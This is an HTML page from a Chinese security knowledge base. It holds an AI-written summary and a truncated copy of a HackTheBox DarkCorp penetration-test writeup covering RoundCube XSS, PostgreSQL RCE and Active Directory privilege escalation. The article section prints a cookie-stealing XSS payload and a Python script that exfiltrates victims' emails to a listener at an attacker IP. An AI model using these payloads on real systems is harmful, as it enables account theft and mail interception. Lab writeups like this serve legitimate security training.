@@ -1,0 +1,254 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>记一次艰难的多级域内渗透过程 - 安全知识库</title>
+    <style>
+        :root {
+            --primary: #2196f3;
+            --primary-dark: #1976d2;
+            --accent: #00bcd4;
+            --bg: #f5f7fa;
+            --card-bg: #ffffff;
+            --text: #333;
+            --text-light: #666;
+            --border: #e0e0e0;
+            --tag-bg: #e3f2fd;
+            --tag-text: #1565c0;
+            --danger: #f44336;
+        }
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, "Helvetica Neue", Arial, "PingFang SC", "Microsoft YaHei", sans-serif;
+            background: var(--bg);
+            color: var(--text);
+            line-height: 1.6;
+        }
+        /* 顶部横幅 */
+        .hero {
+            background: linear-gradient(135deg, var(--primary), var(--accent));
+            color: #fff;
+            padding: 60px 20px 40px;
+            text-align: center;
+            box-shadow: 0 4px 20px rgba(0,0,0,.15);
+        }
+        .hero h1 { font-size: 2.4em; margin-bottom: 10px; }
+        .hero p { font-size: 1.1em; opacity: .9; }
+        .hero .stats { margin-top: 20px; display: flex; justify-content: center; gap: 30px; flex-wrap: wrap; }
+        .hero .stat { text-align: center; }
+        .hero .stat .num { font-size: 2em; font-weight: 700; }
+        .hero .stat .label { font-size: .85em; opacity: .85; }
+        /* 导航/筛选 */
+        .toolbar {
+            background: var(--card-bg);
+            padding: 15px 20px;
+            border-bottom: 1px solid var(--border);
+            position: sticky; top: 0; z-index: 100;
+            box-shadow: 0 2px 8px rgba(0,0,0,.06);
+        }
+        .toolbar-inner {
+            max-width: 1200px; margin: 0 auto;
+            display: flex; gap: 12px; align-items: center; flex-wrap: wrap;
+        }
+        .toolbar input[type="text"] {
+            flex: 1; min-width: 200px;
+            padding: 8px 14px; border: 1px solid var(--border);
+            border-radius: 20px; font-size: .95em; outline: none;
+        }
+        .toolbar input[type="text"]:focus { border-color: var(--primary); }
+        .toolbar select {
+            padding: 8px 12px; border: 1px solid var(--border);
+            border-radius: 20px; background: #fff; cursor: pointer; font-size: .9em;
+        }
+        /* 标签云 */
+        .tag-cloud {
+            max-width: 1200px; margin: 20px auto; padding: 0 20px;
+            display: flex; gap: 10px; flex-wrap: wrap; justify-content: center;
+        }
+        .tag-cloud a {
+            padding: 5px 14px; background: var(--tag-bg); color: var(--tag-text);
+            border-radius: 15px; text-decoration: none; font-size: .85em;
+            transition: .2s;
+        }
+        .tag-cloud a:hover { background: var(--primary); color: #fff; }
+        .tag-cloud a .count { opacity: .6; font-size: .85em; }
+        /* 文章列表 */
+        .container { max-width: 1200px; margin: 0 auto; padding: 20px; }
+        .article-grid {
+            display: grid; grid-template-columns: repeat(auto-fill, minmax(340px, 1fr));
+            gap: 20px;
+        }
+        .card {
+            background: var(--card-bg); border-radius: 12px; overflow: hidden;
+            box-shadow: 0 2px 12px rgba(0,0,0,.08); transition: .25s;
+            display: flex; flex-direction: column;
+        }
+        .card:hover { transform: translateY(-4px); box-shadow: 0 8px 24px rgba(0,0,0,.12); }
+        .card-banner { width: 100%; height: 170px; object-fit: cover; background: linear-gradient(135deg,#eceff1,#cfd8dc); }
+        .card-body { padding: 16px 18px; flex: 1; display: flex; flex-direction: column; }
+        .card-meta { font-size: .8em; color: var(--text-light); margin-bottom: 8px; }
+        .card-meta .site-badge {
+            display: inline-block; padding: 2px 8px; border-radius: 10px;
+            background: var(--tag-bg); color: var(--tag-text); margin-right: 8px; font-weight: 600;
+        }
+        .card-title { font-size: 1.05em; font-weight: 600; margin-bottom: 8px; line-height: 1.4; }
+        .card-title a { color: var(--text); text-decoration: none; }
+        .card-title a:hover { color: var(--primary); }
+        .card-summary { font-size: .88em; color: var(--text-light); flex: 1; }
+        .card-tags { margin-top: 10px; display: flex; gap: 6px; flex-wrap: wrap; }
+        .card-tag {
+            padding: 2px 10px; border-radius: 12px; font-size: .75em;
+            background: var(--tag-bg); color: var(--tag-text);
+        }
+        .card-tag.unmatched { background: #fff3e0; color: #e65100; }
+        .card-footer { margin-top: 12px; display: flex; justify-content: space-between; align-items: center; }
+        .card-footer a.read { color: var(--primary); text-decoration: none; font-size: .85em; font-weight: 600; }
+        .card-footer a.read:hover { text-decoration: underline; }
+        /* 单文章详情 */
+        .detail { max-width: 860px; margin: 0 auto; padding: 30px 20px 60px; }
+        .detail h1 { margin-bottom: 12px; line-height: 1.3; }
+        .detail .meta { color: var(--text-light); margin-bottom: 24px; font-size: .9em; }
+        .detail .analysis {
+            background: var(--card-bg); border-radius: 12px; padding: 24px 28px;
+            box-shadow: 0 2px 12px rgba(0,0,0,.06); white-space: pre-wrap;
+            line-height: 1.8; font-size: .95em;
+        }
+        .detail .section-title { margin: 20px 0 10px; font-size: 1.1em; color: var(--primary-dark); }
+        .back-link { color: var(--primary); text-decoration: none; margin-bottom: 20px; display: inline-block; }
+        .back-link:hover { text-decoration: underline; }
+        .empty { text-align: center; padding: 60px 20px; color: var(--text-light); }
+        footer { text-align: center; padding: 30px; color: var(--text-light); font-size: .85em; }
+        @media (max-width: 600px) {
+            .hero h1 { font-size: 1.6em; }
+            .article-grid { grid-template-columns: 1fr; }
+        }
+    </style>
+</head>
+<body>
+    <div class="hero">
+        <h1>📡 安全知识库</h1>
+        <p>技术博客文章 AI 分析与可视化收集</p>
+    </div>
+<div class="detail">
+    <a class="back-link" href="../index.html">← 返回列表</a>
+    <h1>记一次艰难的多级域内渗透过程</h1>
+    <div class="meta">
+        <span class="site-badge" style="display:inline-block;padding:2px 8px;border-radius:10px;background:#e3f2fd;color:#1565c0;font-weight:600;">xz</span>
+        发布日期：2026-01-31
+ · 作者：vghost · <a href="https://xz.aliyun.com/news/91554" target="_blank" rel="noopener" style="color:#2196f3;">查看原文 ↗</a>    </div>
+
+    <div style="margin-bottom:16px;">
+        <strong>原始标签：</strong>
+        <span style="padding:2px 8px;background:#f5f5f5;border-radius:8px;font-size:.8em;margin:2px;">渗透测试</span>
+    </div>
+
+    <div style="margin-bottom:20px;">
+        <strong>AI 匹配标签：</strong>
+        <div class="tag-group" style="margin-top:8px;">
+            <span class="card-tag" style="display:inline-block;padding:4px 12px;border-radius:12px;font-size:.9em;background:#e3f2fd;color:#1565c0;">主机安全</span>：横向移动、权限提升、持久化        </div>
+    </div>
+
+    <h2 class="section-title">📋 AI 分析报告</h2>
+    <div class="analysis">- 攻击事件背景：本文是一篇针对 HackTheBox 靶场机器 DarkCorp 的完整渗透测试复盘（Writeup），记录了从外网打点到最终夺取域控权限的多级域内渗透全过程。目标环境为混合架构：外网 Linux Web 服务器（drip.htb，部署 RoundCube 邮件框架）与内网 Windows Active Directory 域环境（darkcorp.htb，含域控制器 DC-01 与成员服务器 WEB-01）。虽然原始标签为&#39;渗透测试&#39;，但文章核心技术内容围绕域内横向移动、多级权限提升与持久化技术展开，与主机安全类别下的攻击技术标签高度吻合。
+
+- 时间线：①外网信息收集：nmap 端口扫描发现 22/80 端口，子域名枚举发现 drip.htb 与 mail.drip.htb；②识别 RoundCube 框架并利用 CVE-2024-42009，通过精心构造的电子邮件窃取受害者邮件；③构造基于 onanimationstart 事件的 XSS payload，配合自建 HTTP 服务器接收 base64 编码回传数据，从邮件中获取内网 Analytics dashboard 线索；④在密码重置功能处验证 PostgreSQL SQL 注入；⑤利用 DO $$ 匿名块执行 COPY TO PROGRAM 实现 SQL 注入到 RCE，获取反弹 shell；⑥内网信息收集：获取数据库凭据、GPG 解密（密码为 DB_PASS）、破解 victor.r 与 ebelford 的密码 hash；⑦BloodHound 分析发现 victor.r（低权限）经 GPO_MANAGER → WriteOwner → SECURITYUPDATES → GPLink 至域控制器的提权链路；⑧在 WEB-01 的 5000 端口发现 Victor 凭据（victor.r/victor1gustavo@#），分析其基于会话/令牌的身份验证机制；⑨使用 krbrelayx 将 Kerberos 中继至 SMB，结合 DnsAdmins 组权限添加 DNS 记录（ADIDNS 投毒）；⑩利用 WEB-01 机器账户 hash 通过 S4U2Self 伪造 Administrator 服务票据，以 wmiexec 登录；⑪通过修改 GPO 向域控写入 SSH authorized_keys，最终获取 root/域控权限。
+
+- 攻击原理：①CVE-2024-42009 为 RoundCube 邮件系统漏洞，攻击者可通过构造恶意邮件窃取并发送受害者邮件；②XSS 数据外带：利用 CSS animation-name 属性与 onanimationstart 事件触发脚本执行，通过 fetch 将邮件内容 base64 编码后回传攻击者监听服务器，再用 XPath 提取 messagebody 内容；③PostgreSQL RCE：在 DO $$ 块中通过 CHR() 函数拼接 &#39;COPY (SELECT \&#39;\&#39;) TO PROGRAM&#39; 语句执行系统命令（bash -i 反弹 shell），CHR 编码拼接用于绕过输入过滤；④BloodHound 图分析：基于 AD 对象间 ACL 关系（MemberOf、WriteOwner、GPLink）计算从低权限用户到域控的最短攻击路径；⑤GPO 滥用提权：GPO_MANAGER 组拥有 GPO 管理权限，通过 WriteOwner 夺取 SECURITYUPDATES 组所有权，该组 GPO 链接到域控制器，修改 GPO 即可在 DC 上执行代码；⑥Kerberos/NTLM 中继：机器账户（svc_acc$）密码为域控自动生成的高强度随机串无法离线破解，故改用 krbrelayx 将 Kerberos 认证中继至 SMB，svc_acc 隶属 DnsAdmins 组可直接添加 DNS 记录实现 ADIDNS 投毒；⑦S4U2Self 票据伪造：使用机器账户 NTLM hash 与域 SID（S-1-5-21-3432610366-2163336488-3604236847）生成 Administrator 的 cifs/web-01 服务票据，配合 faketime 规避时间偏差校验，实现无口令横向认证。
+
+- 攻击详情：文章给出了完整的技术细节，包括 XSS payload（body title/name 属性注入）、Python 自动化利用脚本（POST 注入 + HTTP 服务器监听 + base64 解码 + lxml XPath 提取）、PostgreSQL RCE 语句、nxc 获取域 SID、ticketer.py 票据伪造与 wmiexec 登录命令等；凭据利用链条为：DB_PASS → GPG 解密 → SQL 库中 hash 破解 → victor.r 域凭据 → WEB-01 机器 hash → Administrator 伪造票据；涉及的关键域内对象包括 TAYLOR.B.ADM、GPO_MANAGER、SECURITYUPDATES、DnsAdmins、DC-01.DARKCORP.HTB；nmap 输出显示域控开放 88(Kerberos)、389/636(LDAP)、445(SMB)、53(DNS)、464(kpasswd)、3268/3269(全局目录) 等典型 AD 服务端口。
+
+- 攻击特征：①多阶段攻击链：外网 Web 漏洞（XSS/SQLi/RCE）→ 凭据获取 → 内网横向 → 域内提权 → 域控沦陷，体现典型的多级域内渗透模式；②混合环境渗透：先突破 Linux 外网边界，再转入 Windows AD 域内渗透；③认证协议滥用：大量利用 Kerberos、NTLM、LDAP、DNS 等 AD 原生协议进行中继与票据伪造，无需破解明文口令即可完成横向移动；④ACL/GPO 危险权限滥用：通过 BloodHound 识别 WriteOwner、GPO 管理权等错误权限配置实现权限提升；⑤持久化手段：通过修改链接到域控的 GPO 向 DC 写入 SSH authorized_keys（ssh-ed25519 公钥），实现持久访问；⑥防御规避痕迹：PostgreSQL payload 使用 CHR() 编码拼接绕过过滤，票据伪造使用 faketime 规避 Kerberos 时间校验。</div>
+    <p style="margin-top:10px;color:#999;font-size:.8em;">分析时间：2026-12-19T23:20:18</p>
+
+    <h2 class="section-title">📄 文章正文</h2>
+    <div class="analysis" style="white-space:pre-wrap;">外网打点
+端口扫描
+使用nmap进行端口探测，发小存在22和80端口开放。
+然后探测其确定版本。
+子域名枚举
+接着进行子域名枚举。
+然后发现存在drip这个域名。
+访问singup路径，提示404.
+接着测试另一个域名：mail.drip.htb.
+目录遍历
+接着进行目录遍历。
+CVE-2024-42009
+接着进行漏洞利用，发现是 RoundCube框架的，存在一个cve漏洞。
+通过精心构造的电子邮件窃取并发送受害者的电子邮件。
+漏洞利用
+构建poc，然后进行漏洞尝试。
+payload编写
+构建payload，然后通过该payload进行文件读写操作
+&lt;body title=&#34;bgcolor=foo&#34; name=&#34;bar style=animation-name:progress-bar-stripes onanimationstart=document.body.appendChild(Object.assign(document.createElement(&#39;script&#39;),{src:&#39;http://10.10.14.8:7777/?c=&#39;+document.cookie})) foo=bar&#34;&gt;Foo&lt;/body&gt;
+读取邮件
+通过构建好的payload进行文件读取
+import sys
+import requests
+from http.server import BaseHTTPRequestHandler, HTTPServer
+import base64
+import threading
+from lxml import html
+
+# Configuration - 已修改IP和端口
+TARGET_URL = &#39;http://drip.htb/contact&#39;
+LISTEN_PORT = 7000  # 端口改为7000
+LISTEN_IP = &#39;10.10.16.4&#39;  # IP改为10.10.16.4
+
+# Payload for the POST request - 注意这里的回调地址也同步修改了
+start_mesg = &#39;&lt;body title=&#34;bgcolor=foo&#34; name=&#34;bar style=animation-name:progress-bar-stripes onanimationstart=fetch(\&#39;/?_task=mail&amp;_action=show&amp;_uid=&#39;
+message = sys.argv[1]
+# 回调地址中的IP和端口已同步更新
+end_mesg = &#39;&amp;_mbox=INBOX&amp;_extwin=1\&#39;).then(r=&gt;r.text()).then(t=&gt;fetch(`http://10.10.16.4:7000/c=${btoa(t)}`)) foo=bar&#34;&gt;Foo&lt;/body&gt;&#39;
+
+post_data = {
+&#39;name&#39;: &#39;asdf&#39;,
+&#39;email&#39;: &#39;asdf&#39;,
+&#39;message&#39;: f&#34;{start_mesg}{message}{end_mesg}&#34;,
+&#39;content&#39;: &#39;html&#39;,
+&#39;recipient&#39;: &#39;bcase@drip.htb&#39;
+}
+
+print(f&#34;{start_mesg}{message}{end_mesg}&#34;)
+
+# Headers for the POST request
+headers = {
+&#39;Host&#39;: &#39;drip.htb&#39;,
+&#39;Cache-Control&#39;: &#39;max-age=0&#39;,
+&#39;Upgrade-Insecure-Requests&#39;: &#39;1&#39;,
+&#39;Origin&#39;: &#39;http://drip.htb&#39;,
+&#39;Content-Type&#39;: &#39;application/x-www-form-urlencoded&#39;,
+&#39;User-Agent&#39;: &#39;Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/123.0.6312.122 Safari/537.36&#39;,
+&#39;Accept&#39;: &#39;text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7&#39;,
+&#39;Referer&#39;: &#39;http://drip.htb/index&#39;,
+&#39;Accept-Encoding&#39;: &#39;gzip, deflate, br&#39;,
+&#39;Accept-Language&#39;: &#39;en-US,en;q=0.9&#39;,
+&#39;Cookie&#39;: &#39;session=eyJfZnJlc2giOmZhbHNlfQ.Z6fOBw.u9iWIiki2cUK55mmcizrzU5EJzE&#39;,
+&#39;Connection&#39;: &#39;close&#39;
+}
+
+# Function to send the POST request
+def send_post():
+    response = requests.post(TARGET_URL, data=post_data, headers=headers)
+    print(f&#34;[+] POST Request Sent! Status Code: {response.status_code}&#34;)
+
+# Custom HTTP request handler to capture and decode the incoming data
+class RequestHandler(BaseHTTPRequestHandler):
+    def do_GET(self):
+        if &#39;/c=&#39; in self.path:
+            encoded_data = self.path.split(&#39;/c=&#39;)[1]
+            decoded_data = base64.b64decode(encoded_data).decode(&#39;latin-1&#39;)
+            print(f&#34;[+] Received data {decoded_data}&#34;)
+            tree = html.fromstring(decoded_data)
+            # XPath query to find the div with id &#39;messagebody&#39;
+            message_body = tree.xpath(&#39;//div[@id=&#34;messagebody&#34;]&#39;)
+            # Check if the div exists and extract the content
+            if message_body:
+                print(f&#34;message_body length is:{len(message_body)}&#34;)
+          
+...(正文已截断，完整内容请查看原文)</div>
+</div>
+    <footer>
+        由知识收集程序自动生成 · 数据来源：xz    </footer>
+</body>
+</html>
